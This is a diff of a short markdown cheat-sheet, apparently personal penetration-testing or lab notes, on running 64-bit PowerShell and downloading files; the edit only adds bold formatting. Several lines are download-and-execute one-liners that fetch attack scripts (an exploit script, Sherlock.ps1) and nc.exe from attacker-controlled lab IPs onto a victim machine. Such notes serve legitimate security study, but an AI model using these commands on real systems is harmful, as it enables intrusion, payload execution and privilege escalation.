@@ -6,18 +6,18 @@
 * https://www.tutorialspoint.com/powershell/index.htm
 
 ## Directory
-* Win2012: (64 bit) C:\Windows\SysNative\WindowsPowershell\v1.0\powershell.exe
+* Win2012: (64 bit) **`C:\Windows\SysNative\WindowsPowershell\v1.0\powershell.exe`**
 
 ## ExecutionPolicy
 ![image](https://user-images.githubusercontent.com/55306768/74001086-d0800c80-499c-11ea-9211-83c21155d7bb.png)
 
 ## Run using powershell 64 bit
 * `%SystemRoot%\sysnative\WindowsPowerShell\v1.0\powershell.exe`
-* `%SystemRoot%\sysnative\WindowsPowerShell\v1.0\powershell.exe "IEX(New-Object Net.WebClient).downloadString('http://10.10.14.10/39719.ps1')"`
+* **`%SystemRoot%\sysnative\WindowsPowerShell\v1.0\powershell.exe "IEX(New-Object Net.WebClient).downloadString('http://10.10.14.10/39719.ps1')"`**
 
 ## Download file
 * https://github.com/lethanhtung01011980/Notes/wiki/File-transfer-PowerShell
-* `powershell.exe (New-Object System.Net.WebClient).DownloadFile('http://10.10.14.9/nc.exe', 'C:\Users\kostas\Desktop\nc.exe')`
+* **`powershell.exe (New-Object System.Net.WebClient).DownloadFile('http://10.10.14.9/nc.exe', 'C:\Users\kostas\Desktop\nc.exe')`**
 * (Not working?) In PS Shell, PS > `IEX(New-Object Net.Webclient).downloadString('http://10.10.14.4/Sherlock.ps1')`
 
 ## Run
